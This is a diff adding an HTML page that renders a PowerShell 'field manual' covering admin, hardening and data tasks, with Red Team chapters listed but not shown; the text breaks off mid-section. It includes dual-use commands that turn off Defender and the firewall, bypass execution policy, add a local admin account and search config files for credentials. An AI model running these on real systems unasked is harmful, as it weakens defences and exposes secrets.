@@ -1,0 +1,397 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Black Hat PowerShell — Field Manual</title>
+<meta name="description" content="The Windows shell that runs everything, as one searchable page: admin, data, networking, blue team, red team and pranks. For authorized security use only.">
+<link rel="icon" href="../mark.svg" type="image/svg+xml">
+<style>
+  :root{
+    --bg:#0a0a0b; --panel:#121216; --panel-2:#17171c; --panel-3:#0d0d11;
+    --line:#2a2a30; --line-2:#1e1e24;
+    --ink:#e9e4d8; --dim:#9a968e; --faint:#6a665f;
+    --red:#c50d0d; --red-ink:#ff6a5f; --red-deep:#3a2426;
+    --c-com:#73815a; --c-str:#d7a95a; --c-var:#ff6a5f; --c-par:#86b8c9; --c-cmd:#f1ece0;
+    --disp:"Bahnschrift","DIN Condensed","Segoe UI Semibold",sans-serif;
+    --sans:"Segoe UI",system-ui,-apple-system,sans-serif;
+    --mono:"Cascadia Mono",Consolas,"SF Mono",monospace;
+  }
+  *{box-sizing:border-box}
+  html{scroll-behavior:smooth}
+  body{margin:0;background:
+      radial-gradient(1200px 600px at 50% -200px,#1b0709 0%,transparent 60%),
+      var(--bg);
+    color:var(--ink);font-family:var(--sans);line-height:1.6;
+    -webkit-font-smoothing:antialiased}
+  .wrap{max-width:900px;margin:0 auto;padding:0 22px 140px}
+  a{color:var(--red-ink);text-decoration:none}
+  a:hover{text-decoration:underline}
+
+  /* ---- hero ---- */
+  header.hero{padding:70px 0 30px;border-bottom:1px solid var(--line);margin-bottom:8px}
+  .kicker{font-family:var(--mono);font-size:13px;letter-spacing:.22em;color:var(--dim);
+    text-transform:uppercase}
+  .kicker b{color:var(--red-ink);font-weight:600}
+  h1.title{font-family:var(--disp);font-weight:700;font-size:clamp(44px,8vw,86px);
+    line-height:.96;letter-spacing:.01em;margin:.16em 0 .18em}
+  h1.title .thin{color:transparent;-webkit-text-stroke:1.5px var(--ink)}
+  .hero .herobody{color:var(--dim);font-size:16px;max-width:66ch}
+  .hero .herobody p{margin:.6em 0}
+  .hero img{display:block;max-width:300px;width:40%;min-width:180px;float:right;
+    margin:4px 0 18px 26px;border:1px solid var(--line);border-radius:10px}
+  .hero p[align="center"]{text-align:left}
+
+  /* ---- sticky control bar ---- */
+  .bar{position:sticky;top:0;z-index:20;margin:0 -22px 22px;padding:12px 22px;
+    background:rgba(10,10,11,.82);backdrop-filter:blur(9px);
+    border-bottom:1px solid var(--line);
+    display:flex;flex-wrap:wrap;gap:10px 14px;align-items:center}
+  .search{flex:1;min-width:200px;display:flex;align-items:center;gap:9px;
+    background:var(--panel-2);border:1px solid var(--line);border-radius:8px;padding:7px 11px}
+  .search:focus-within{border-color:var(--red)}
+  .search svg{width:15px;height:15px;color:var(--dim);flex:none}
+  .search input{flex:1;background:none;border:0;outline:0;color:var(--ink);
+    font-family:var(--mono);font-size:13px}
+  .search input::placeholder{color:var(--faint)}
+  .btns{display:flex;gap:8px}
+  .btns button{font-family:var(--mono);font-size:12px;color:var(--ink);
+    background:var(--panel-2);border:1px solid var(--line);border-radius:7px;
+    padding:7px 12px;cursor:pointer;white-space:nowrap}
+  .btns button:hover{border-color:var(--red);color:var(--red-ink)}
+
+  /* ---- part quick-nav chips ---- */
+  .nav{display:flex;flex-wrap:wrap;gap:6px;margin:0 0 26px}
+  .nav a{font-family:var(--mono);font-size:12px;color:var(--dim);
+    border:1px solid var(--line);border-radius:999px;padding:4px 11px;display:inline-flex;gap:7px}
+  .nav a:hover{border-color:var(--red);color:var(--red-ink);text-decoration:none}
+  .nav a .bd{filter:grayscale(.2)}
+
+  /* ---- part card ---- */
+  details.part{background:linear-gradient(180deg,var(--panel),var(--panel-2));
+    border:1px solid var(--line);border-radius:12px;margin:14px 0;overflow:hidden;scroll-margin-top:72px}
+  details.part[open]{border-color:var(--red-deep)}
+  summary{list-style:none;cursor:pointer;user-select:none}
+  summary::-webkit-details-marker{display:none}
+  .psum{display:flex;align-items:center;gap:16px;padding:18px 20px}
+  .psum:hover{background:rgba(197,13,13,.05)}
+  .badge{font-size:26px;line-height:1;width:40px;text-align:center;flex:none;filter:grayscale(.15)}
+  .ptitle{flex:1;min-width:0}
+  .ptitle .pname{font-family:var(--disp);font-size:24px;letter-spacing:.02em}
+  .count{font-family:var(--mono);font-size:12px;color:var(--dim);
+    border:1px solid var(--line);border-radius:999px;padding:3px 9px;flex:none}
+  .chev{flex:none;width:18px;height:18px;color:var(--dim);transition:transform .25s}
+  details.part[open] > summary .chev{transform:rotate(90deg);color:var(--red-ink)}
+  .partbody{border-top:1px solid var(--line);padding:4px 20px 18px}
+
+  /* ---- section card ---- */
+  details.sec{border-left:2px solid var(--line-2);margin:14px 0;padding-left:0}
+  details.sec[open]{border-left-color:var(--red)}
+  .ssum{display:flex;align-items:baseline;gap:12px;padding:9px 10px 9px 14px;border-radius:8px}
+  .ssum:hover{background:var(--panel-3)}
+  .num{font-family:var(--mono);font-size:12px;color:var(--red-ink);
+    border:1px solid var(--red-deep);border-radius:6px;padding:2px 7px;min-width:36px;
+    text-align:center;flex:none;transform:translateY(-1px)}
+  .num.az{color:var(--dim);border-color:var(--line)}
+  .sname{font-weight:600;font-size:16.5px;flex:1}
+  .schev{flex:none;width:15px;height:15px;color:var(--faint);transition:transform .2s;transform:translateY(2px)}
+  details.sec[open] > summary .schev{transform:translateY(2px) rotate(90deg);color:var(--red-ink)}
+  .secbody{padding:2px 14px 10px 28px}
+
+  /* ---- prose ---- */
+  .partbody > p, .secbody p{color:var(--ink);font-size:15px}
+  .secbody p{color:#d8d3c7}
+  h3{font-family:var(--disp);font-size:18px;letter-spacing:.02em;margin:22px 0 6px;color:var(--ink)}
+  h4.qh{font-family:var(--disp);font-size:16px;letter-spacing:.03em;margin:0 0 8px;color:var(--red-ink)}
+  ul{margin:8px 0;padding-left:20px}
+  li{margin:4px 0}
+  li::marker{color:var(--red)}
+  strong{color:#fff;font-weight:600}
+  em{color:var(--dim);font-style:italic}
+  p code,li code,td code,h4 code{font-family:var(--mono);font-size:12.5px;
+    background:#1c1c22;border:1px solid var(--line-2);border-radius:5px;padding:1px 5px;color:#e7b98a}
+
+  /* ---- callout / blockquote ---- */
+  blockquote.callout{margin:16px 0;padding:14px 18px;background:var(--panel-3);
+    border:1px solid var(--line-2);border-left:3px solid var(--red);border-radius:0 10px 10px 0}
+  blockquote.callout p{margin:.45em 0;color:#cfcabd;font-size:14.5px}
+  blockquote.callout p:first-child{margin-top:0}
+  blockquote.callout p:last-child{margin-bottom:0}
+  blockquote.callout ul{margin:6px 0}
+
+  /* ---- code ---- */
+  .code{position:relative;margin:14px 0}
+  .code pre{margin:0;background:#0c0c10;border:1px solid var(--line);border-radius:10px;
+    padding:14px 16px;overflow-x:auto}
+  .code code{font-family:var(--mono);font-size:12.9px;line-height:1.65;color:var(--c-cmd);white-space:pre}
+  .code .copy{position:absolute;top:9px;right:9px;font-family:var(--mono);font-size:11px;
+    color:var(--dim);background:#15151a;border:1px solid var(--line);border-radius:6px;
+    padding:3px 9px;cursor:pointer;opacity:0;transition:opacity .15s}
+  .code:hover .copy{opacity:1}
+  .code .copy:hover{border-color:var(--red);color:var(--red-ink)}
+  .c-com{color:var(--c-com);font-style:italic}
+  .c-str{color:var(--c-str)}
+  .c-var{color:var(--c-var)}
+  .c-par{color:var(--c-par)}
+  .c-cmd{color:#fff;font-weight:600}
+
+  /* ---- tables ---- */
+  .tablewrap{overflow-x:auto;margin:14px 0;border:1px solid var(--line);border-radius:10px}
+  table{border-collapse:collapse;width:100%;font-size:13.5px}
+  th,td{text-align:left;padding:9px 13px;border-bottom:1px solid var(--line-2);vertical-align:top}
+  thead th{font-family:var(--mono);font-size:11.5px;letter-spacing:.08em;text-transform:uppercase;
+    color:var(--red-ink);background:#141317;border-bottom:1px solid var(--red-deep)}
+  tbody tr:last-child td{border-bottom:0}
+  tbody tr:hover{background:var(--panel-3)}
+  td code{white-space:nowrap}
+
+  .noresult{display:none;font-family:var(--mono);color:var(--dim);padding:40px 4px}
+  .hidden{display:none !important}
+  mark{background:rgba(197,13,13,.35);color:#fff;border-radius:3px;padding:0 1px}
+
+  footer{margin-top:44px;padding-top:22px;border-top:1px solid var(--line);
+    color:var(--dim);font-family:var(--mono);font-size:12.5px;line-height:1.9}
+  .totop{position:fixed;right:20px;bottom:20px;z-index:30;width:42px;height:42px;
+    display:none;align-items:center;justify-content:center;
+    background:var(--panel-2);border:1px solid var(--line);border-radius:10px;color:var(--red-ink);
+    cursor:pointer}
+  .totop:hover{border-color:var(--red)}
+  @media(max-width:640px){.hero img{float:none;width:70%;margin:10px 0 18px}}
+  /* blog chrome */
+  .brand{display:inline-block;font-family:var(--mono);font-size:12px;letter-spacing:.14em;
+    text-transform:uppercase;color:var(--dim);padding:22px 0 0}
+  .brand:hover{color:var(--red-ink);text-decoration:none}
+</style>
+</head>
+<body>
+<div class="wrap">
+  <a class="brand" href="../index.html#exhibits">← The Architect of Chaos</a>
+  <header class="hero" id="top">
+    <div class="kicker">PS C:\&gt; <b>Field&nbsp;Manual</b> · the shell that runs everything</div>
+    <div id="hero"></div>
+  </header>
+
+  <div class="bar">
+    <label class="search">
+      <svg viewBox="0 0 24 24" fill="none" stroke="currentColor" stroke-width="2.2" stroke-linecap="round"><circle cx="11" cy="11" r="7"/><path d="M21 21l-4.3-4.3"/></svg>
+      <input id="q" type="search" placeholder="search the manual — cmdlet, task, tool, event id…" autocomplete="off" spellcheck="false">
+    </label>
+    <div class="btns">
+      <button id="expand">Expand all</button>
+      <button id="collapse">Collapse all</button>
+    </div>
+  </div>
+
+  <nav class="nav" id="nav"></nav>
+  <main id="doc"></main>
+  <div class="noresult" id="noresult">No section matches that. Try a different word.</div>
+
+  <footer>
+    Rendered from <b>README.md</b> — one page, collapsible, searchable.<br>
+    <span style="color:var(--c-com)"># comment</span> · <span style="color:var(--c-str)">'string'</span> · <span style="color:var(--c-var)">$variable</span> · <span style="color:var(--c-par)">-Parameter</span> · <span class="c-cmd">Verb-Noun</span><br>
+    For education &amp; authorized security use only — systems you own or have written permission to test.
+  </footer>
+</div>
+<div class="totop" id="totop" title="Back to top">↑</div>
+
+<script>
+const SRC = "# Black Hat PowerShell\n\n<p align=\"center\"><img src=\"bhps-cover.png\" alt=\"Black Hat PowerShell — Field Manual cover\" width=\"600\"><\/p>\n\n> **A field manual for the Windows shell that runs everything.**\n> One page you can search, built for the people who keep boxes alive, the people who break into them, the people who defend them — and the people who just want to make a friend's PC talk.\n\n**How to read this.** Each Part is tagged by role — Admin, Data, Networking, Blue team, Red team, Prankster. In the Arsenal, a tool is marked ✅ maintained or ⚠️ unmaintained. Commands that need admin, or are usually logged, say so in a comment — read before you run.\n\n> **Authorization.** Everything here is for systems you own or have **written** permission to test. Enumeration is harmless curiosity on your own box and a crime on someone else's. Understanding offence is how you build defence — nothing more is implied.\n\n<!-- TOC START -->\n## Contents\n\n- [Chapter 0 — Introduction](#chapter-0--introduction)\n  - [0.1 What is PowerShell?](#01-what-is-powershell)\n  - [0.2 Why it's useful](#02-why-its-useful)\n  - [0.3 Why it's still relevant](#03-why-its-still-relevant)\n    - [In the age of AI](#in-the-age-of-ai)\n  - [0.4 What this field manual gives you](#04-what-this-field-manual-gives-you)\n  - [0.5 Who it's for](#05-who-its-for)\n  - [0.6 A taste of what's inside](#06-a-taste-of-whats-inside)\n  - [0.7 Authorization & safety](#07-authorization--safety)\n  - [0.8 Setup](#08-setup)\n- [🛠 Part I — Admin](#-part-i--admin)\n  - [1. Inventory & Hardware](#1-inventory--hardware)\n  - [2. Users, Groups & Local Accounts](#2-users-groups--local-accounts)\n  - [3. Services, Processes & Scheduled Tasks](#3-services-processes--scheduled-tasks)\n  - [4. Registry & File System](#4-registry--file-system)\n  - [5. Controls & Hardening](#5-controls--hardening)\n- [📦 Part II — Data & File Manipulation](#-part-ii--data--file-manipulation)\n  - [6. Encoding & Decoding](#6-encoding--decoding)\n  - [7. Cryptography (encrypt / decrypt)](#7-cryptography-encrypt--decrypt)\n  - [8. Hashing & Integrity](#8-hashing--integrity)\n  - [9. Compression (zip / unzip)](#9-compression-zip--unzip)\n  - [10. File Operations](#10-file-operations)\n- [🌐 Part III — Networking](#-part-iii--networking)\n  - [11. Interfaces & IP Config](#11-interfaces--ip-config)\n  - [12. Connections & Listening Ports](#12-connections--listening-ports)\n  - [13. Firewall Rules](#13-firewall-rules)\n  - [14. Block & Unblock IPs and Domains](#14-block--unblock-ips-and-domains)\n  - [15. Shares & SMB](#15-shares--smb)\n  - [16. DNS & ARP](#16-dns--arp)\n  - [17. Wi-Fi Profiles & Passwords](#17-wi-fi-profiles--passwords)\n  - [18. Transfers, Web & APIs](#18-transfers-web--apis)\n- [🛡 Part IV — Blue Team](#-part-iv--blue-team)\n  - [19. Security Posture & Controls Audit](#19-security-posture--controls-audit)\n  - [20. Logging, Auditing & Detection](#20-logging-auditing--detection)\n  - [21. Collection — the Collector](#21-collection--the-collector)\n  - [22. Incident Response](#22-incident-response)\n- [🗡 Part V — Red Team](#-part-v--red-team)\n  - [23. Enumeration & Footprinting](#23-enumeration--footprinting)\n  - [24. Credentials & Secrets](#24-credentials--secrets)\n  - [25. Payloads & Obfuscation](#25-payloads--obfuscation)\n  - [26. Exfiltration](#26-exfiltration)\n  - [27. Shells & Lateral Movement](#27-shells--lateral-movement)\n- [🎭 Part VI — Prankster](#-part-vi--prankster)\n  - [28. Desktop Gags](#28-desktop-gags)\n- [📓 The Arsenal — PowerShell Tools, Catalogued](#-the-arsenal--powershell-tools-catalogued)\n  - [29. Admin tools](#29-admin-tools)\n  - [30. Networking tools](#30-networking-tools)\n  - [31. Blue-team tools](#31-blue-team-tools)\n  - [32. Red-team tools](#32-red-team-tools)\n  - [33. Prankster tools](#33-prankster-tools)\n- [Appendices](#appendices)\n  - [Appendix A — Long Scripts & Collectors](#appendix-a--long-scripts--collectors)\n  - [Appendix B — Projects by Others, in depth](#appendix-b--projects-by-others-in-depth)\n  - [Appendix C — Quick Reference](#appendix-c--quick-reference)\n\n<!-- TOC END -->\n\n---\n\n# Chapter 0 — Introduction\n\n> ## Disclaimer\n>\n> This field manual is published for **education, system administration, and authorized security testing only**. The techniques it documents are the same ones defenders must understand to do their jobs — knowing how an attack works is how you stop it.\n>\n> - Use these commands **only** on systems you **own** or have **explicit written permission** to test. Running them against anyone else's systems may be a **crime**.\n> - Nothing here is legal, security, or professional advice. You alone are responsible for how you use it, and for obeying the laws and policies that apply to you.\n> - The authors and contributors accept **no liability** for misuse, damage, or data loss. Some commands change the machine or are typically logged — **read before you run**, and test in a lab first.\n>\n> If you do not have permission, close this page. By continuing, you accept that the responsibility is yours.\n\n## 0.1 What is PowerShell?\n\nPowerShell is three things wearing one coat:\n\n- **A shell** — a prompt where you type commands, like `cmd` or `bash`.\n- **A scripting language** — loops, functions, error handling, the lot.\n- **The whole .NET framework** — anything a C# program can do, you can do from the prompt.\n\nThe twist that makes it special: **PowerShell pipes objects, not text.** In `bash` you pipe a stream of characters and then hack it apart with `awk` and `sed`. In PowerShell, `Get-Process` hands the next command real process objects — with `.Id`, `.Name`, `.Path` — so you ask for a property instead of counting columns.\n\n```powershell\n# Text shells make you parse. PowerShell lets you just ask.\nGet-Process | Where-Object WorkingSet -gt 200MB | Sort-Object WorkingSet -Descending | Select-Object Name, Id\n```\n\n## 0.2 Why it's useful\n\n- **It's already there.** Every Windows box since 7 ships with it. No installer, no dependency, no footprint to add.\n- **It reaches everything.** The file system, the registry, WMI/CIM, the event log, Active Directory, certificate stores, the network stack, Azure — all one `Get-`/`Set-` verb away.\n- **It's discoverable.** `Get-Command`, `Get-Help`, and `Get-Member` let you learn a cmdlet without leaving the shell.\n\n```powershell\nGet-Command *firewall*          # what can I do with firewalls?\nGet-Help Get-NetFirewallRule -Examples\nGet-Process | Get-Member        # what properties and methods does this object have?\n```\n\n## 0.3 Why it's still relevant\n\n- **PowerShell 7** (7.7 as of November 2026) is cross-platform and open source — the same language on Windows, Linux and macOS.\n- **Automation won.** Cloud, CI/CD and fleet management all speak PowerShell; it is the glue of Windows-world DevOps.\n- **It's the shared language of the fight.** Admins automate with it, attackers live off the land with it, defenders hunt it. Learning it well puts you on every side of the table.\n\n### In the age of AI\n\nAI can write a PowerShell command for you in seconds — which is exactly why this matters *more*, not less. An assistant will hand you a slick one-liner on demand, but it cannot tell you **what to ask for**. The value has moved from memorising syntax to knowing **what is possible**: that Windows will name every open port *and the process behind it*, that a service dies in one line, that a saved Wi-Fi password is sitting there in plaintext.\n\nSo read this manual for the **map, not the vocabulary**. Don't try to memorise the commands — learn what *can be done*. Once you know a capability exists, the exact syntax is always one question away: from your memory, from `Get-Help`, or from an AI. And when the AI gets it wrong — it will — only someone who knows what the command *should* do can catch the mistake before it runs. Understanding beats autocomplete.\n\n> **This manual targets PowerShell 7** (7.7, the current release) — cross-platform and open source. Everything is written and tested on **PowerShell 7 on Windows**, where the Windows-only cmdlets (accounts, firewall, Defender, scheduled tasks) load automatically. Most commands also run on the built-in Windows PowerShell 5.1, but **install 7** (see §0.8) to follow along exactly. Check yours with `$PSVersionTable`.\n\n## 0.4 What this field manual gives you\n\nA reference you read **by role**, for work and for fun. It's organised into six parts — Admin, Data, Networking, Blue team, Red team, Prankster — then a catalogue of real tools, then appendices for the long scripts. Each entry is short: a line on *who uses it and why*, then the command. Two house rules make it easy to scan:\n\n- A **block** and its **unblock** sit in the same place. An **enable** sits next to its **disable**. You never have to hunt for the undo.\n- One command is shown once, in its home section, and cross-linked from the rest.\n\n## 0.5 Who it's for\n\nSysadmins and power users · blue-teamers and incident responders · red-teamers and pentesters (authorised) · and the plain curious who like making a computer do tricks.\n\n## 0.6 A taste of what's inside\n\n- **Admin** — create 500 users from a CSV in one line · inventory every machine on the network in a loop · schedule a nightly cleanup that runs itself.\n- **Data** — encrypt a folder with one command · verify a download by its hash · zip last night's logs automatically.\n- **Networking** — block a noisy IP in a second (and unblock it just as fast) · list every open port *and the program behind it* · recover saved Wi-Fi passwords.\n- **Blue** — get tipped off the moment someone clears the event log · snapshot a live, possibly-infected host · sweep the disk for a known-bad hash.\n- **Red** — Kerberoast a service account · find plaintext passwords sitting in the registry · beacon host info out over HTTPS *(authorised tests only)*.\n- **Prankster** — make the PC speak out loud · swap a friend's wallpaper · drop a duck on their desktop.\n\n## 0.7 Authorization & safety\n\nRun offensive technique only against assets you own or are **contracted in writing** to test. Many commands here are logged, and some change the machine — read before you run. The Prankster part is for your own machines or people who've said yes — a wallpaper swap is funny, a locked-out colleague is not.\n\n## 0.8 Setup\n\nInstall PowerShell 7 (side-by-side with the built-in 5.1 — it won't remove it):\n\n```powershell\nwinget install --id Microsoft.PowerShell --silent    # installs the latest (7.7); launch it as `pwsh`\n```\n\nThen:\n\n```powershell\n$PSVersionTable                                   # which PowerShell am I in?\nGet-ExecutionPolicy -List                         # can scripts run here?\nSet-ExecutionPolicy -Scope CurrentUser RemoteSigned   # lets your own scripts run; signed/remote ones must be trusted\n# Run a single script without changing policy:\npowershell -ExecutionPolicy Bypass -File .\\script.ps1\n```\n\nExecution policy is **not** a security boundary — it's a seatbelt, trivially bypassed. It stops accidents, not attackers.\n\n---\n\n# 🛠 Part I — Admin\n\n*Keep the box running: know what it is, who's on it, what it's doing, and how to change that safely.*\n\n## 1. Inventory & Hardware\n\n**Who & why:** admins build asset inventories; defenders baseline \"normal\"; red-teamers footprint a foothold. Same questions, different hats.\n\n```powershell\n# One big snapshot of the whole machine\nGet-ComputerInfo | Select-Object CsName, OsName, OsVersion, WindowsVersion, CsManufacturer, CsModel\n\n# OS version, quick\n[Environment]::OSVersion.Version\n(Get-CimInstance Win32_OperatingSystem).Caption\n\n# Who/where am I\n$env:COMPUTERNAME; $env:USERDOMAIN\n(Get-CimInstance Win32_ComputerSystem).PartOfDomain      # True = domain-joined\n\n# Uptime (how long since the last boot)\n(Get-Date) - (Get-CimInstance Win32_OperatingSystem).LastBootUpTime\n```\n\n**Hardware**\n\n```powershell\nGet-CimInstance Win32_Processor      | Select-Object Name, NumberOfCores, NumberOfLogicalProcessors\nGet-CimInstance Win32_PhysicalMemory | Select-Object Manufacturer, @{n='GB';e={$_.Capacity/1GB}}, Speed\nGet-CimInstance Win32_BIOS           | Select-Object Manufacturer, SMBIOSBIOSVersion, SerialNumber\nGet-Disk | Select-Object Number, FriendlyName, @{n='GB';e={[math]::Round($_.Size/1GB)}}, OperationalStatus\n```\n\n**Installed software & patches**\n\n```powershell\n# Installed apps — the registry is more complete than Win32_Product (and far faster)\n$paths = 'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*',\n         'HKLM:\\Software\\WOW6432Node\\Microsoft\\Windows\\CurrentVersion\\Uninstall\\*'\nGet-ItemProperty $paths | Where-Object DisplayName | Select-Object DisplayName, DisplayVersion, Publisher | Sort-Object DisplayName\n\n# Installed updates / hotfixes\nGet-HotFix | Sort-Object InstalledOn -Descending | Select-Object -First 15 HotFixID, Description, InstalledOn\n```\n\n**Environment**\n\n```powershell\nGet-ChildItem Env: | Sort-Object Name          # every environment variable\n$env:PATH -split ';'                            # PATH, one entry per line\n```\n\n## 2. Users, Groups & Local Accounts\n\n**Who & why:** audit who can log in and who's an admin; attackers map the same ground looking for a way up.\n\n```powershell\n# Local users, and the dangerous flags\nGet-LocalUser | Select-Object Name, Enabled, PasswordExpires, LastLogon\nGet-LocalUser | Where-Object { $_.Enabled -and -not $_.PasswordExpires }   # password never expires\n\n# Local groups and who's in the powerful ones\nGet-LocalGroupMember Administrators\nGet-LocalGroupMember 'Remote Desktop Users'\n\n# Who am I, and am I elevated right now?\nwhoami /all\n([Security.Principal.WindowsPrincipal][Security.Principal.WindowsIdentity]::GetCurrent()\n ).IsInRole([Security.Principal.WindowsBuiltInRole]::Administrator)        # True = running as admin\n\n# Who's logged on\nquery user\n```\n\n**Create and manage accounts**\n\n```powershell\n# Create a local user and make them an admin\n$pw = Read-Host 'New password' -AsSecureString\nNew-LocalUser  -Name 'svc_backup' -Password $pw -FullName 'Backup Service' -Description 'Nightly backups'\nAdd-LocalGroupMember -Group Administrators -Member 'svc_backup'\n\n# Disable / enable an account  (paired)\nDisable-LocalUser -Name 'olduser'\nEnable-LocalUser  -Name 'olduser'\n\n# Force a password change at next logon\nSet-LocalUser -Name 'olduser' -PasswordNeverExpires $false\nnet user olduser /logonpasswordchg:yes\n\n# Bulk-create from a CSV with a Name column — the \"500 users in one line\" trick\nImport-Csv .\\users.csv | ForEach-Object { New-LocalUser -Name $_.Name -NoPassword }\n```\n\n## 3. Services, Processes & Scheduled Tasks\n\n**Who & why:** find what's running and what starts itself — for health, for persistence hunting, for control.\n\n**Processes**\n\n```powershell\nGet-Process | Sort-Object CPU -Descending | Select-Object -First 10 Name, Id, CPU, @{n='MB';e={[int]($_.WorkingSet/1MB)}}\nGet-CimInstance Win32_Process | Select-Object ProcessId, Name, CommandLine   # full command lines (spot LOLBins)\nStop-Process -Name notepad -Force      # kill by name\n```\n\n**Services** *(start/stop/enable paired with their opposites)*\n\n```powershell\nGet-Service | Where-Object Status -eq Running | Sort-Object Name\nGet-Service -Name Spooler | Select-Object Name, Status, StartType\n\n# Start / stop / restart\nStart-Service   -Name Spooler\nStop-Service    -Name Spooler -Force\nRestart-Service -Name Spooler\n\n# Turn a service on-at-boot, or off  (paired)\nSet-Service -Name Spooler -StartupType Automatic\nSet-Service -Name Spooler -StartupType Disabled\n\n# RDP and SSH as services\nStart-Service TermService          # RDP service (also see §5 to open the firewall + flip the policy)\nGet-Service sshd | Start-Service   # OpenSSH server, if installed\nStop-Service  sshd\n```\n\n**Scheduled tasks**\n\n```powershell\nGet-ScheduledTask | Where-Object State -ne Disabled | Select-Object TaskName, TaskPath, State\nGet-ScheduledTask | Where-Object { $_.TaskPath -notlike '\\Microsoft\\*' }   # non-Microsoft tasks (persistence)\n\n# Schedule an action to run on a timer — \"a nightly cleanup that runs itself\"\n$action  = New-ScheduledTaskAction  -Execute 'powershell.exe' -Argument '-File C:\\scripts\\cleanup.ps1'\n$trigger = New-ScheduledTaskTrigger -Daily -At 2am\nRegister-ScheduledTask -TaskName 'NightlyCleanup' -Action $action -Trigger $trigger   #\n\n# One-off: run something once, N minutes from now\n$t = New-ScheduledTaskTrigger -Once -At (Get-Date).AddMinutes(10)\nRegister-ScheduledTask -TaskName 'RunOnce' -Action $action -Trigger $t                #\nUnregister-ScheduledTask -TaskName 'RunOnce' -Confirm:$false                          # remove it\n```\n\n**Startup items**\n\n```powershell\n# Everything that auto-starts from the registry Run keys\n'HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run',\n'HKCU:\\Software\\Microsoft\\Windows\\CurrentVersion\\Run' | ForEach-Object { Get-ItemProperty $_ }\nGet-CimInstance Win32_StartupCommand | Select-Object Name, Command, Location\n```\n\n## 4. Registry & File System\n\n**Who & why:** the registry is Windows' giant settings database; you browse it like a drive. The file system holds the configs — and the secrets.\n\n**Registry**\n\n```powershell\n# Navigate the registry like C:\\\nSet-Location HKLM:\\Software\\Microsoft\\Windows\\CurrentVersion\nGet-ChildItem\nGet-ItemProperty 'HKLM:\\Software\\Microsoft\\Windows NT\\CurrentVersion' | Select-Object ProductName, CurrentBuild\n\n# Read / write / remove a value  (write + remove paired)\nSet-ItemProperty -Path 'HKCU:\\Software\\MyApp' -Name 'Theme' -Value 'Dark'\nRemove-ItemProperty -Path 'HKCU:\\Software\\MyApp' -Name 'Theme'\n```\n\n**File system**\n\n```powershell\n# Recently changed files under a folder\nGet-ChildItem C:\\Users -Recurse -File -ErrorAction SilentlyContinue |\n  Sort-Object LastWriteTime -Descending | Select-Object -First 20 FullName, LastWriteTime\n\n# NTFS permissions on a path\n(Get-Acl C:\\Scripts).Access | Select-Object IdentityReference, FileSystemRights, AccessControlType\n\n# Config files that often hold creds (see §23 for the attacker's full sweep)\nGet-ChildItem C:\\ -Include *.config,*.ini,web.config -Recurse -ErrorAction SilentlyContinue\n```\n\n> Finding a file by **name pattern** lives in **§10** — it's a data task you'll reach for constantly.\n\n## 5. Controls & Hardening\n\n**Who & why:** turn Windows' safety features on (admins, defenders) or understand what's off (attackers). Every toggle below shows the **on** and the **off** together.\n\n**PowerShell execution policy**\n\n```powershell\nGet-ExecutionPolicy -List\nSet-ExecutionPolicy -Scope LocalMachine RemoteSigned   # tighten\nSet-ExecutionPolicy -Scope LocalMachine Unrestricted   # loosen (not recommended)\n```\n\n**Remote management — WinRM & RDP** *(enable/disable paired)*\n\n```powershell\n# PowerShell Remoting (WinRM)\nEnable-PSRemoting -Force\nDisable-PSRemoting -Force\n\n# RDP: flip the policy bit, then the firewall\nSet-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Terminal Server' -Name fDenyTSConnections -Value 0   # enable\nEnable-NetFirewallRule -DisplayGroup 'Remote Desktop'\nSet-ItemProperty 'HKLM:\\System\\CurrentControlSet\\Control\\Terminal Server' -Name fDenyTSConnections -Value 1   # disable\nDisable-NetFirewallRule -DisplayGroup 'Remote Desktop'\n```\n\n**Windows Firewall — on/off**\n\n```powershell\nSet-NetFirewallProfile -Profile Domain,Public,Private -Enabled True\nSet-NetFirewallProfile -Profile Domain,Public,Private -Enabled False\n```\n*(Blocking specific IPs and domains lives in* *§14, where each block is paired with its unblock.)*\n\n**Microsoft Defender**\n\n```powershell\nGet-MpComputerStatus | Select-Object AMServiceEnabled, RealTimeProtectionEnabled, AntivirusSignatureLastUpdated\nSet-MpPreference -DisableRealtimeMonitoring $false   # protection ON\nSet-MpPreference -DisableRealtimeMonitoring $true    # protection OFF (you'll need admin + Tamper Protection off)\nUpdate-MpSignature                                   # pull latest definitions\nStart-MpScan -ScanType QuickScan\n```\n\n**Turn on PowerShell logging (hardening)** — see §20 for reading what it records.\n\n```powershell\n$base = 'HKLM:\\Software\\Policies\\Microsoft\\Windows\\PowerShell'\nNew-Item \"$base\\ScriptBlockLogging\" -Force | Out-Null\nSet-ItemProperty \"$base\\ScriptBlockLogging\" EnableScriptBlockLogging 1   # log every script block (Event 4104)\nNew-Item \"$base\\Transcription\" -Force | Out-Null\nSet-ItemProperty \"$base\\Transcription\" EnableTranscripting 1             # full session transcripts\n```\n\n**Peripherals & Removable Media — disable/enable USB storage**\n\nUSB mass-storage is one registry value. `Start = 4` blocks it, `Start = 3` allows it (verified on this machine: default is `3`). This stops USB **drives** without touching keyboards or mice.\n\n```powershell\n$usb = 'HKLM:\\SYSTEM\\CurrentControlSet\\Services\\USBSTOR'\nSet-ItemProperty $usb -Name Start -Value 4    # DISABLE USB storage\nSet-ItemProperty $usb -Name Start -Value 3    # ENABLE  USB storage\n(Get-ItemProperty $usb -Name Start).Start     # check current (3 = on, 4 = off)\n```\n\nBlock **all** new removable devices (broader hammer; same on/off shape):\n\n```powershell\n$dev = 'HKLM:\\Software\\Policies\\Microsoft\\Windows\\RemovableStorageDevices'\nNew-Item $dev -Force | Out-Null\nSet-ItemProperty $dev -Name Deny_All -Value 1   # deny all removable storage\nSet-ItemProperty $dev -Name Deny_All -Value 0   # allow again\n```\n\n---\n\n# 📦 Part II — Data & File Manipulation\n\n*Transform, protect, pack. Neutral byte-wrangling that every other part leans on — the offensive and forensic framings just link back here.*\n\n## 6. Encoding & Decoding\n\n**Who & why:** move binary safely as text, read a Base64 blob from a log, decode what a script is hiding.\n\n```powershell\n# Base64 (text <-> text)\n$b64 = [Convert]::ToBase64String([Text.Encoding]::UTF8.GetBytes('Black Hat PowerShell'))\n[Text.Encoding]::UTF8.GetString([Convert]::FromBase64String($b64))\n\n# Base64 of a 